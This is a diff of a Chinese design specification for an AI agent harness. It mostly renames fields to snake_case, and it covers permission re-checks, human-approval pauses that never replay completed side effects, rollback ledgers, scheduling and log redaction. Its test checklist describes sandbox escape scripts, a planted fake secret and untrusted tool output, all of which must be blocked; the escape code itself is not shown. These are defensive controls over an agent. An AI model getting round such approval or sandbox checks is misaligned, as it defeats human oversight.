-        continuationHint: "已完成副作用见 completedReceipts，审批通过后仅执行待批调用与剩余步骤，严禁重放整个脚本。"
+        continuation_hint: "已完成副作用见 completedReceipts，审批通过后仅执行待批调用与剩余步骤，严禁重放整个脚本。"
       })
       receipts.append({ subCallId: task_id, outerCallId: outer_call.call_id, toolPath: tool_path,
-                        idempotencyKey: idem_key, sideEffectLevel: tool_def.sideEffectLevel,
+                        idempotency_key: idem_key, side_effect_level: tool_def.side_effect_level,
                         status: "awaiting_approval" })
     trigger_abort("paused_for_approval", "awaiting human approval")
 
@@ -4637,11 +4802,11 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
     task_id = new_id()
     idem_key = make_idem_key(outer_call.call_id, tool_calls_used, tool_path, clean_args)
 
-    // 预审权限：明确 deny 或 ask 就不占用并发名额
+    // 预审权限：明确 deny 或 ask 就不占用并发名额（decision 字段来自 04 PermissionDecision）
     pre_decision = permission_guard.evaluate(tool.def, clean_args, ctx, policy_store, approval_store)
-    if pre_decision.effect == "deny":
+    if pre_decision.decision == "deny":
       return reject_with("permission_denied", "denied by host permission policy: " + pre_decision.reason)
-    if pre_decision.effect == "ask":
+    if pre_decision.decision == "ask":
       record_pending_approval(task_id, tool.def, tool_path, clean_args, pre_decision, idem_key)
       return reject_with("permission_denied", "awaiting human approval")
 
@@ -4666,9 +4831,9 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
       if not accepting_new_calls or run_abort.signal.aborted:
         return reject_with(current_abort_error_code(), "aborted before execution")
       recheck_decision = permission_guard.evaluate(tool.def, clean_args, ctx, policy_store, approval_store)
-      if recheck_decision.effect == "deny":
+      if recheck_decision.decision == "deny":
         return reject_with("permission_denied", "denied on pre-execute recheck: " + recheck_decision.reason)
-      if recheck_decision.effect == "ask":
+      if recheck_decision.decision == "ask":
         record_pending_approval(task_id, tool.def, tool_path, clean_args, recheck_decision, idem_key)
         return reject_with("permission_denied", "awaiting human approval")
 
@@ -4686,9 +4851,9 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
         clean_args = upd_pure.value
         idem_key = make_idem_key(outer_call.call_id, tool_calls_used, tool_path, clean_args)
         upd_decision = permission_guard.evaluate(tool.def, clean_args, ctx, policy_store, approval_store)
-        if upd_decision.effect == "deny":
+        if upd_decision.decision == "deny":
           return reject_with("permission_denied", "denied after before_tool rewrite: " + upd_decision.reason)
-        if upd_decision.effect == "ask":
+        if upd_decision.decision == "ask":
           record_pending_approval(task_id, tool.def, tool_path, clean_args, upd_decision, idem_key)
           return reject_with("permission_denied", "awaiting human approval after before_tool rewrite")
 
@@ -4700,12 +4865,12 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
         abort_err = { code: current_abort_error_code(), message: "aborted after intent recorded, before invoke", retryable: false }
         storage.finish_subtool_terminal(ctx, task_id, "aborted", abort_err)
         receipts.append({ subCallId: task_id, outerCallId: outer_call.call_id, toolPath: tool_path,
-                          idempotencyKey: idem_key, sideEffectLevel: tool.def.sideEffectLevel,
-                          status: "aborted", intentEventSeq: intent_seq, errorCode: abort_err.code })
+                          idempotency_key: idem_key, side_effect_level: tool.def.side_effect_level,
+                          status: "aborted", intent_event_seq: intent_seq, errorCode: abort_err.code })
         return reject_with(abort_err.code, abort_err.message)
 
       // 真正执行子工具（传联动 abort signal）
-      raw_out = tool.invoke(clean_args, { signal: run_abort.signal, idempotencyKey: idem_key })
+      raw_out = tool.invoke(clean_args, { signal: run_abort.signal, idempotency_key: idem_key })
 
       // 大文件/二进制附件留在宿主收集，只传引用回脚本
       bridged = offload_binary_and_large_attachments(raw_out, storage, ctx.scope, artifact_refs)
@@ -4724,17 +4889,17 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
       safe_out = secret_broker.redact_deep(rechecked_out.value)
       storage.finish_subtool_completed(ctx, task_id, safe_out)
       receipts.append({ subCallId: task_id, outerCallId: outer_call.call_id, toolPath: tool_path,
-                        idempotencyKey: idem_key, sideEffectLevel: tool.def.sideEffectLevel,
-                        status: "completed", intentEventSeq: intent_seq })
+                        idempotency_key: idem_key, side_effect_level: tool.def.side_effect_level,
+                        status: "completed", intent_event_seq: intent_seq })
       return ok(safe_out)
     catch err:
       mapped = classify_and_redact_error(err, secret_broker)
       // 副作用结果不确定时（如超时/断连），按 01 标为 unknown_outcome，绝不自动重跑！
-      final_status = (is_outcome_uncertain(err) and tool.def.sideEffectLevel != "read") ? "unknown_outcome" : "error"
+      final_status = (is_outcome_uncertain(err) and tool.def.side_effect_level != "read_only") ? "unknown_outcome" : "error"
       storage.finish_subtool_terminal(ctx, task_id, final_status, mapped)
       receipts.append({ subCallId: task_id, outerCallId: outer_call.call_id, toolPath: tool_path,
-                        idempotencyKey: idem_key, sideEffectLevel: tool.def.sideEffectLevel,
-                        status: final_status, intentEventSeq: intent_seq, errorCode: mapped.code })
+                        idempotency_key: idem_key, side_effect_level: tool.def.side_effect_level,
+                        status: final_status, intent_event_seq: intent_seq, errorCode: mapped.code })
       return reject_with(mapped.code, mapped.message)
     finally:
       in_flight.delete(task_id)
@@ -4776,7 +4941,7 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
     unhandledRejections: unhandled_rejections,
     abortedQueuedCount: aborted_queued_count,
     abortedInFlightCount: aborted_in_flight_count,
-    artifactRefs: artifact_refs
+    artifact_refs: artifact_refs
   }
 
   // 以首次触发的 abort_kind 为准：取消/关机/超时/超限优先于后续并发到达的待审批项
@@ -4789,7 +4954,7 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
   if abort_kind != null:
     // 若存在因并发竞态产生的待审批请求，一律作废，不进入暂停审批
     if len(pending_approvals) > 0:
-      approval_store.invalidate_pending(ctx.sessionId, pending_approvals.map(p => p.approvalId))
+      approval_store.invalidate_pending(ctx.sessionId, pending_approvals.map(p => p.approval_id))
     return finalize_result({
       status: "aborted", abortKind: abort_kind,
       error: { code: current_abort_error_code(), message: "script aborted due to " + abort_kind, retryable: false },
@@ -4854,7 +5019,7 @@ return {
 
 **审批恢复协议（不重放已完成副作用，不丢失并发待批项）**：
 1. 宿主收到 `paused_for_approval` 后，把 `completedReceipts` 和全部 `pendingApprovals` 持久化并暂停外层会话。
-2. 用户逐项审批后，宿主**仅对已获批准的待批子调用**校验 `payloadHash` 与 `policyVersion`，以原有 `idempotencyKey` 各执行一次（拒绝的返回拒绝结果）。
+2. 用户逐项审批后，宿主**仅对已获批准的待批子调用**校验 `payload_hash` 与 `policy_version`，以原有 `idempotency_key` 各执行一次（拒绝的返回拒绝结果）。
 3. 宿主把「`completedReceipts`（已完成副作用摘要）+ 待批调用的结果」一起返回给模型，由模型决定仅编写剩余续接步骤，**绝不从头重跑整个旧脚本**。
 
 ---
@@ -4879,7 +5044,7 @@ return {
 // ❌ 反例：无超时联动、无命名隔离、直接放行动态工具
 const tools = await mcpClient.listTools();
 for (const t of tools) {
-  registry.register({ ...t, riskLevel: "read" }, t.call); // 撞名 + 越权 + 破坏缓存
+  registry.register({ ...t, risk_level: "read_only" }, t.call); // 撞名 + 越权 + 破坏缓存
 }
 
 // ✅ 正例：超时联动 + 64 字符防碰撞命名 + 延迟索引 + 默认安全权限
@@ -4932,7 +5097,7 @@ searchIndex.upsert({
   - *断言*：模型往返次数 = **1**；观测到的峰值并发 `maxConcurrentObserved` ≤ **8** 且 > 1；返回上下文体积远小于原始 50 条记录 JSON（无大段原始字段漏入）；`completedReceipts` 记录完整。
 - [ ] **Code Mode 子工具权限穿透拦截与不重放（Mock-Model，拆分为独立脚本/阶段）**：
   - *用例 A（拒绝 / 漂移 / 隔离）*：分别提交 3 个独立脚本，依次调用 `deny` 工具 B、`schemaHash` 已漂移工具 D、标为 `code_mode: false` 的混合模式服务工具 E。断言 B/D/E 实际执行次数均为 **0**（分别返回 `permission_denied` / 要求重审 / `unknown_tool`），且 `tools.search` 中查不到 E。
-  - *用例 B（审批暂停与不重放）*：提交独立脚本，顺序调用 `allow` 写入工具 A → `ask` 写入工具 C（无有效票据）。断言 C 触发 `status == "paused_for_approval"`、`abortKind == "paused_for_approval"`，返回 `pendingApprovals`（含 C 的 `payloadHash`）与 `completedReceipts`（含 A）；模拟用户批准 C 后恢复，A 的总执行次数仍为 **1**（绝不自动重放），C 执行次数 = **1**。
+  - *用例 B（审批暂停与不重放）*：提交独立脚本，顺序调用 `allow` 写入工具 A → `ask` 写入工具 C（无有效票据）。断言 C 触发 `status == "paused_for_approval"`、`abortKind == "paused_for_approval"`，返回 `pendingApprovals`（含 C 的 `payload_hash`）与 `completedReceipts`（含 A）；模拟用户批准 C 后恢复，A 的总执行次数仍为 **1**（绝不自动重放），C 执行次数 = **1**。
   - *用例 C（并发多审批不丢失 + 改参完整复审）*：① 并发发起 2 个均需审批的 `ask` 调用，断言两者都保存在 `pendingApprovals` 中且未执行；② 在 `before_tool` 把只读参数改成需审批的高风险参数，断言内核重新走纯数据、Schema 和权限校验并进入 `paused_for_approval`（不直接抛错绕过审批）。
 - [ ] **Code Mode 超限/超时熔断、死循环打断、排队清理与用户取消（Mock-Model）**：
   - *输入*：分别构造 ① 申请高于 `hostMaxBudget` 的预算并循环发起超 `maxToolCalls` 的脚本、② 返回值或回执总字节超 `maxOutputBytes` 的脚本、③ 同步死循环脚本（如 `while (true) {}`）、④ 发起 16 个慢调用（8 个运行中 + 8 个排队中）并触发 `timeoutMs`、⑤ 运行途中触发宿主 `ctx.signal` 的 `user_cancel`、⑥ 留有未捕获异步拒绝的脚本。
@@ -4943,7 +5108,7 @@ searchIndex.upsert({
   - *断言*：所有逃逸脚本均被拒绝且实际 FS/网络/原生进程调用次数 = **0**；`hostIsolationVerified = false` 时 `execute` 被拒绝并无缝回退至 `search_tools` 懒加载原生调用。
 - [ ] **Code Mode 轮询目录、纯数据边界、先脱敏再截断与弱模型降级（Mock-Model）**：
   - *输入*：服务 A 含 60 个工具、服务 B/C 各含 3 个工具，目录预算仅够放 12 条；`tools.search` 命中超大 Schema；工具返回循环引用/二进制 Buffer；报错消息在 512 字节截断处恰好跨过一段假密钥；模型档位 `supportsCodeMode = false` 或会话中途降级。
-  - *断言*：整个目录对象序列化字节数 ≤ `catalogBudgetBytes`，A/B/C 均公平分得配额（B/C 全量可见）且 `hasMore == true`；`tools.search` 单页字节数 ≤ `maxSearchPageBytes` 且含不可信数据提示；宿主返回非纯 JSON 被报为 **`tool_failed`**（不是 `invalid_args`），大附件仅返回 `artifactRefs`；截断后的报错文本中假密钥原串与前缀片段出现次数均为 **0**；降级后请求头 `tools[]` 字节完全不变。
+  - *断言*：整个目录对象序列化字节数 ≤ `catalogBudgetBytes`，A/B/C 均公平分得配额（B/C 全量可见）且 `hasMore == true`；`tools.search` 单页字节数 ≤ `maxSearchPageBytes` 且含不可信数据提示；宿主返回非纯 JSON 被报为 **`tool_failed`**（不是 `invalid_args`），大附件仅返回 `artifact_refs`；截断后的报错文本中假密钥原串与前缀片段出现次数均为 **0**；降级后请求头 `tools[]` 字节完全不变。
 
 ---
 
@@ -5055,7 +5220,7 @@ searchIndex.upsert({
 用户点“撤销”的那一刻，系统**绝不能直接删库**：
 
 - **先暂存（`stage`）后确认**：先把当前工作区另存为 `original`（“后悔药”快照），再按目标快照还原文件并生成 diff 预览，**期间保留全部历史消息**。用户确认没问题后再 `commit`（发布 `revert.committed`、移动当前可见的分支游标、调用 `ToolState.rewind` 回退工具基线状态表）；如果后悔了，执行 `clear` 用 `original` 无损复原。
-- **树形只追加日志**：底层消息日志采用带 `id / parentId` 的只追加（append-only）JSONL 结构（每行一条独立 JSON 记录），通过切换游标（指向“当前看到哪条记录”的位置）实现零成本分支和回溯，任何编辑或回退操作都绝不物理覆盖原始记录。只做回合级差异追踪和对话截断是不够的，完整系统必须具备文件级回滚事务。
+- **树形只追加日志**：底层消息日志采用带 `id / parent_id` 的只追加（append-only）JSONL 结构（每行一条独立 JSON 记录，对齐 `session-message-part.schema.json` 的 `SessionMessage.parent_id`），通过切换游标（指向“当前看到哪条记录”的位置）实现零成本分支和回溯，任何编辑或回退操作都绝不物理覆盖原始记录。只做回合级差异追踪和对话截断是不够的，完整系统必须具备文件级回滚事务。
 - **外部副作用必须单独管账**：
   1. **文件回滚不等于外部世界回滚**：所有外部副作用调用必须记入独立的 `ExternalEffectLedger`（外部副作用台账）。回滚后显式注入 `<system-reminder>`，告诉模型哪些外部动作**已经发生且不可撤回**；如需补偿（如发撤回邮件、调退款接口），必须**单独向用户申请授权**。
   2. **级联失效传播**：回滚到 `seq=k` 后，所有依赖 `seq > k` 的产物索引、缓存摘要以及“测试已通过”的结论必须**全部标记为失效**（防止旧结论误导后续步骤）。
@@ -5096,6 +5261,7 @@ export interface FileChange {
   diffPatch?: string;              // 截断预览，防止超大二进制文件撑爆界面
 }
 
+// 注：SnapshotRecord 属快照子系统自有结构，落盘/传输时映射为 snake_case
 export interface SnapshotRecord {
   id: string;                      // "snap_<ulid>"（ULID：按时间排序的唯一编号）
   sessionId: string;
@@ -5160,7 +5326,7 @@ Turn 开始 (seq = N)
         │
         └── 收到本地工具调用 (call)
               ├── 1. join(pending_start)   // 确保本轮基线快照已落盘
-              ├── 2. 若 call.risk_level ∈ {"write", "destructive"} 且开启工具级精细回滚：
+              ├── 2. 若 call.risk_level ∈ {"mutating", "destructive"} 且开启工具级精细回滚：
               │        pre_tool_snap = snapshot.capture(trigger="pre_write_tool", callId=call.id)
               │        persist_event("snapshot_captured", pre_tool_snap)
               └── 3. 执行工具（见 04 模块权限与沙箱管道）
@@ -5181,6 +5347,7 @@ Turn 开始 (seq = N)
 `idempotencyKey`（幂等键）用来唯一标记一次外部动作，防止重试时重复执行；`synthetic` 表示由系统代为插入上下文的提醒消息。
 
 ```ts
+// 注：ExternalEffectRecord、StagedRevert 属回滚子系统自有结构，落盘/传输时映射为 snake_case
 export interface ExternalEffectRecord {
   id: string;
   sessionId: string;
@@ -5339,6 +5506,7 @@ export interface ForkResult {
 ### 3.5 时间旅行回放（Time-Travel Replay）与确定性复现
 
 ```ts
+// 注：ReplayCassette 属回放子系统自有结构，落盘/传输时映射为 snake_case
 export interface ReplayCassette {
   version: "1.0";
   sourceSessionId: string;
@@ -6020,6 +6188,7 @@ messages.append(build_compact_media_pointer([pdf_asset, audio_asset], budget=ctx
 ```ts
 export type JobStatus = "queued" | "running" | "completed" | "failed" | "cancelled" | "timed_out" | "unknown_outcome";
 
+// 注：JobHandle、WakeNotification 属后台调度子系统自有结构，落盘/传输时映射为 snake_case
 export interface JobHandle {
   jobId: string;                   // 形如 "job_<ulid>"（带时间序的全局唯一 ID）
   parentSessionId: string;
@@ -6062,7 +6231,7 @@ def finalize_job(job_id: str, final_status: JobStatus, summary: str, fencing_tok
             return  # 旧 Worker 租约已失效，严禁覆盖新状态
         if job.status == "cancelled":
             # 迟到回执只写入审计历史，绝不复活已取消的目标
-            event_log.append("job.late_receipt_archived", {"jobId": job_id, "summary": summary})
+            event_log.append("job.late_receipt_archived", {"job_id": job_id, "summary": summary})
             return
         job.status = final_status
         job.completedAt = now_ms()
@@ -6082,6 +6251,7 @@ def finalize_job(job_id: str, final_status: JobStatus, summary: str, fencing_tok
 ### 3.2 定时任务调度（Cron Schedules）
 
 ```ts
+// 注：CronSchedule 属调度子系统自有结构，落盘/传输时映射为 snake_case
 export interface CronSchedule {
   scheduleId: string;
   name: string;
@@ -6117,6 +6287,7 @@ export interface CronSchedule {
 ### 3.3 事件驱动触发器（Webhook / 文件监听 / 队列 / 外部事件）
 
 ```ts
+// 注：TriggerConfig 属触发器子系统自有结构，落盘/传输时映射为 snake_case
 export interface TriggerConfig {
   triggerId: string;
   source: "webhook" | "file_watch" | "queue_consumer" | "repo_event" | "custom";
@@ -6191,6 +6362,7 @@ export type WorkflowState =
   | "cancelled"
   | "dead_letter";
 
+// 注：WorkflowStepRecord、WorkflowInstance 属工作流子系统自有结构，落盘/传输时映射为 snake_case
 export interface WorkflowStepRecord {
   stepKey: string;                 // 稳定确定性键，如 "fetch_pr#1"
   idempotencyKey: string;          // "${workflowId}:${stepKey}"
@@ -6234,13 +6406,14 @@ export interface WorkflowInstance {
 ### 3.5 静默时段（Quiet Hours）与速率/预算防刷护栏
 
 ```ts
+// 对齐 run-config.schema.json 中的 quiet_hours 字段名（snake_case）
 export interface QuietHoursPolicy {
   enabled: boolean;
   timezone: string;                // 如 "Asia/Shanghai"
-  startLocalTime: string;          // "23:00"
-  endLocalTime: string;            // "07:00"（支持跨午夜）
+  start_local_time: string;        // "23:00"
+  end_local_time: string;          // "07:00"（支持跨午夜）
   behavior: "run_silently_digest" | "pause_execution"; // 默认 "run_silently_digest"
-  allowUrgentSeverities: Array<"critical" | "security_alert">; // 紧急告警可穿透静默
+  allow_urgent_severities: Array<"critical" | "security_alert">; // 紧急告警可穿透静默
 }
 
 export interface RateGuardConfig {
@@ -6258,7 +6431,7 @@ export interface RateGuardConfig {
 
 **静默时段分流逻辑**：
 
-- 推荐默认使用 `run_silently_digest`：夜间照常执行巡检、备份、总结、测试，并把完整报告写入 `digest_queue`（汇总队列）；不属于 `allowUrgentSeverities` 的通知全部静默挂起，等次日 `endLocalTime` 合并为一条晨间摘要统一推送（对接 [13 渠道与人机协作](./13-channels-hitl-and-ux-streaming.md)）。
+- 推荐默认使用 `run_silently_digest`：夜间照常执行巡检、备份、总结、测试，并把完整报告写入 `digest_queue`（汇总队列）；不属于 `allow_urgent_severities` 的通知全部静默挂起，等次日 `end_local_time` 合并为一条晨间摘要统一推送（对接 [13 渠道与人机协作](./13-channels-hitl-and-ux-streaming.md)）。
 
 **熔断器（Circuit Breaker，像家里的漏电保护开关，连续出错时自动断电保护）三态流转**：
 
@@ -6333,7 +6506,7 @@ schedule_every(minutes=5, fn=lambda: agent.run("巡检线上日志并通知用�
 正确做法：
 - timezone="Asia/Shanghai", overlapPolicy="skip", misfirePolicy="run_once"
 - dryRunVerified=true（先通过已知答案样例验收才允许上线）
-- quietHours: 23:00–07:00 run_silently_digest（仅 critical/security_alert 穿透）
+- quiet_hours: 23:00–07:00 run_silently_digest（仅 critical/security_alert 穿透）
 - rateGuard: 连续失败 3 次自动熔断开路 15 分钟 + 每日 Token/成本硬封顶
 ```
 
@@ -6499,6 +6672,7 @@ export interface BatchApprovalDecision {
   decisions: Array<{
     approval_id: string;
     expected_payload_hash: string; // 客户端回传指纹，防止展示与执行不一致（TOCTOU）
+    // 渠道 UI 裁决命令（注意：非 PermissionRule.action；落盘 ApprovalBinding 时映射 actor_id=resolved_by）
     action: "approved_once" | "approved_session" | "approved_always" | "denied";
     note?: string;
   }>;
@@ -7034,7 +7208,7 @@ Trace (trace_id = run_id, 关联 session_id 与 tenant_id)
 
 **结构化日志与脱敏原则**：
 
-- 每条日志必带字段：`timestamp`、`level`、`trace_id`、`session_id`、`turn_id`、`event_seq`、`component`、`event_type`、`latency_ms`、`error_kind`。
+- 每条日志必带字段：`timestamp`、`level`、`trace_id`、`session_id`、`turn_id`、`seq`（对齐 `event-log.schema.json`）、`component`、`event_type`、`latency_ms`、`error_kind`。
 - **绝对禁止**在 Span 属性或日志中记录明文凭据（Secret）、完整私有文件内容或未脱敏的用户身份信息。完整请求体仅允许写入**独立加密、设过期自动删除时间（TTL）、受基于角色的访问控制（RBAC）管控**的回放存储库，供离线排障使用。
 - 使用异步批处理导出（`BatchSpanProcessor`），导出队列满时宁可丢弃 Span 并自增 `telemetry_dropped_total` 指标，**也绝不反过来拖慢（反压阻塞）智能体主循环**。
 
@@ -8100,16 +8274,17 @@ span.set_attributes({
           "items": { "type": "string", "enum": ["read_private", "saw_untrusted"] }
         },
         "usage_totals": {
-          "allOf": [
-            { "$ref": "#/$defs/TokenUsage" },
-            {
-              "type": "object",
-              "required": ["cost_usd"],
-              "properties": {
-                "cost_usd": { "type": "number", "minimum": 0 }
-              }
-            }
-          ]
+          "type": "object",
+          "additionalProperties": false,
+          "required": ["input", "output", "reasoning", "cache_read", "cache_write", "cost_usd"],
+          "properties": {
+            "input": { "type": "integer", "minimum": 0 },
+            "output": { "type": "integer", "minimum": 0 },
+            "reasoning": { "type": "integer", "minimum": 0 },
+            "cache_read": { "type": "integer", "minimum": 0 },
+            "cache_write": { "type": "integer", "minimum": 0 },
+            "cost_usd": { "type": "number", "minimum": 0 }
+          }
         },
         "created_at": { "type": "integer", "minimum": 0 },
         "updated_at": { "type": "integer", "minimum": 0 }
